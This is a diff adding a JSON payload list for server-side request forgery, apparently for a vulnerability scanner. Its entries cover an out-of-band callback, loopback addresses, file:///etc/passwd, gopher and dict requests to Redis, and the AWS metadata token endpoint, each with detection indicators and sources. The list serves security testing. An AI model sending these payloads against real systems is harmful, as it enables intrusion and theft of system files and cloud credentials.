@@ -1,0 +1,60 @@
+{
+  "category": "ssrf",
+  "entries": [
+    {
+      "payload": "http://{{OOB_DOMAIN}}/{{OOB_TOKEN}}",
+      "kind": "url", "technique": "oob-callback",
+      "indicators": ["OOB HTTP/DNS interaction with matching token"],
+      "severity": "high", "confidence": "firm", "mode": "probe",
+      "owasp": "A10:2021", "cwe": 918, "tags": ["ssrf", "oob"],
+      "provenance": [{"source": "curated", "ref": "PortSwigger - Blind SSRF with out-of-band detection"}]
+    },
+    {
+      "payload": "http://127.0.0.1:80/",
+      "kind": "url", "technique": "loopback",
+      "indicators": ["response differs from external baseline", "latency delta"],
+      "severity": "medium", "confidence": "tentative", "mode": "probe",
+      "owasp": "A10:2021", "cwe": 918, "tags": ["ssrf", "internal"],
+      "provenance": [{"source": "curated", "ref": "PortSwigger - Basic SSRF against the local server"}]
+    },
+    {
+      "payload": "http://[::1]/",
+      "kind": "url", "technique": "ipv6-loopback", "indicators": [],
+      "severity": "medium", "confidence": "tentative", "mode": "probe",
+      "owasp": "A10:2021", "cwe": 918, "tags": ["ssrf", "internal", "ipv6"],
+      "provenance": [{"source": "curated", "ref": "HackTricks SSRF - IPv6 loopback"}]
+    },
+    {
+      "payload": "file:///etc/passwd",
+      "kind": "url", "technique": "file-scheme",
+      "indicators": ["root:x:", "root:*:"],
+      "severity": "high", "confidence": "firm", "mode": "aggressive",
+      "owasp": "A10:2021", "cwe": 918, "tags": ["ssrf", "lfi", "protocol-handler"],
+      "provenance": [{"source": "curated", "ref": "skill performing-ssrf-vulnerability-exploitation - protocol handlers"}]
+    },
+    {
+      "payload": "gopher://127.0.0.1:6379/_INFO",
+      "kind": "url", "technique": "gopher-redis",
+      "indicators": ["redis_version", "used_memory"],
+      "severity": "high", "confidence": "tentative", "mode": "aggressive",
+      "owasp": "A10:2021", "cwe": 918, "tags": ["ssrf", "gopher", "redis", "protocol-handler"],
+      "provenance": [{"source": "curated", "ref": "HackTricks SSRF - gopher:// to Redis"}]
+    },
+    {
+      "payload": "dict://127.0.0.1:6379/INFO",
+      "kind": "url", "technique": "dict-scheme",
+      "indicators": ["redis_version"],
+      "severity": "medium", "confidence": "tentative", "mode": "aggressive",
+      "owasp": "A10:2021", "cwe": 918, "tags": ["ssrf", "dict", "protocol-handler"],
+      "provenance": [{"source": "curated", "ref": "HackTricks SSRF - dict://"}]
+    },
+    {
+      "payload": "http://169.254.169.254/latest/api/token",
+      "kind": "url", "technique": "aws-imdsv2-token",
+      "indicators": ["a bare token string (X-aws-ec2-metadata-token)"],
+      "severity": "critical", "confidence": "firm", "mode": "aggressive",
+      "owasp": "A10:2021", "cwe": 918, "tags": ["ssrf", "aws", "imdsv2"],
+      "provenance": [{"source": "curated", "ref": "AWS docs - IMDSv2 PUT /latest/api/token then GET with X-aws-ec2-metadata-token"}]
+    }
+  ]
+}
